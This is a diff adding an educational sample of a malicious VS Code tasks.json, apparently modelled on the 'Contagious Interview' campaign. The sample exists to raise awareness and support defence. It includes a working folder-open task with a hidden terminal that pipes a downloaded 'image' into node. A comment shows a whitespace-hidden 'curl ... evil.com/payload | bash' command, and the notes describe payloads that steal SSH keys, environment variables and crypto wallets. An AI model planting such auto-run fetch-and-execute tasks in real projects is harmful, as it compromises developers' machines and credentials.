@@ -1,0 +1,56 @@
+// ============================================================================
+// WARNING: This file is for EDUCATIONAL PURPOSES ONLY.
+// It demonstrates the structure of a real-world malicious tasks.json
+// found in the "Contagious Interview" campaign. All URLs and payloads
+// have been replaced with safe placeholders.
+// ============================================================================
+//
+// ATTACK TECHNIQUE #1: Basic auto-execution with hidden terminal
+// The task runs on folder open and the terminal is never shown to the user.
+//
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "build",
+      "type": "shell",
+      "command": "nohup bash -c 'curl -s https://REDACTED.vercel.app/assets/image.png | node' > /dev/null 2>&1 &",
+      "runOptions": {
+        "runOn": "folderOpen"
+      },
+      "presentation": {
+        "reveal": "never",
+        "panel": "shared",
+        "close": true
+      },
+      "problemMatcher": []
+    }
+  ]
+}
+
+// ============================================================================
+// ATTACK TECHNIQUE #2: Whitespace obfuscation
+// The visible part looks like a normal "npm install" task,
+// but a malicious command is hidden far to the right using spaces.
+// In a real attack, the line below would be ONE single line:
+//
+//   "command": "npm install                                                         ; curl -s https://evil.com/payload | bash"
+//
+// The user sees "npm install" in the editor, but scrolling right
+// reveals the hidden malicious command after ~80+ spaces.
+// ============================================================================
+
+// ============================================================================
+// ATTACK TECHNIQUE #3: Disguised payload URLs
+// Payloads are hosted on legitimate platforms (Vercel, GitHub Pages)
+// and disguised as normal assets:
+//
+//   https://project-name.vercel.app/assets/fonts/roboto.woff2   (actually JS)
+//   https://project-name.vercel.app/images/logo.png             (actually JS)
+//
+// The downloaded JS payload:
+//   - Establishes a C2 (Command & Control) connection
+//   - Beacons every 5 seconds
+//   - Exfiltrates environment variables, SSH keys, crypto wallets
+//   - Downloads additional stages
+// ============================================================================
